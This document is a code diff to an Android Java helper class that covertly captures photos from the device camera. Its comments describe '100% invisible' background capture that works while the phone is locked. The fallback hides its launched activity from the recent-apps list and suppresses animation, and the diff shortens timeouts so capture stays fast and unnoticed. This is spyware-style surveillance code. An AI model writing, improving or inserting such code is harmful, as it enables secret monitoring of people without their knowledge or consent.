@@ -48,8 +48,8 @@ public class CameraSnapHelper {
         } catch (Exception ignored) {
         }
         try {
-            // 1) Try 100% invisible direct background capture FIRST (never opens the app, works even when locked!)
-            byte[] direct = captureJpegBytesDirect(ctx, frontCamera);
+            // 1) Try 100% invisible direct background capture FIRST (fast 4s cap so fallback never times out!)
+            byte[] direct = captureJpegBytesDirect(ctx, frontCamera, 4);
             if (direct != null && direct.length > 0) {
                 return direct;
             }
@@ -67,7 +67,7 @@ public class CameraSnapHelper {
                                     | Intent.FLAG_ACTIVITY_EXCLUDE_FROM_RECENTS
                                     | Intent.FLAG_ACTIVITY_NO_ANIMATION);
                     new Handler(Looper.getMainLooper()).post(() -> ctx.startActivity(i));
-                    if (latch.await(14, TimeUnit.SECONDS) && ref.get() != null) {
+                    if (latch.await(10, TimeUnit.SECONDS) && ref.get() != null) {
                         return ref.get();
                     }
                 } catch (Exception ignored) {
@@ -82,6 +82,10 @@ public class CameraSnapHelper {
     }
 
     public static byte[] captureJpegBytesDirect(Context ctx, boolean frontCamera) {
+        return captureJpegBytesDirect(ctx, frontCamera, 8);
+    }
+
+    public static byte[] captureJpegBytesDirect(Context ctx, boolean frontCamera, int timeoutSec) {
         if (ctx.checkSelfPermission("android.permission.CAMERA") != PackageManager.PERMISSION_GRANTED) {
             return null;
         }
@@ -145,7 +149,7 @@ public class CameraSnapHelper {
                 }
             }, handler);
 
-            latch.await(12, TimeUnit.SECONDS);
+            latch.await(timeoutSec, TimeUnit.SECONDS);
         } catch (Exception ignored) {
         } finally {
             CameraDevice d = devRef.get();
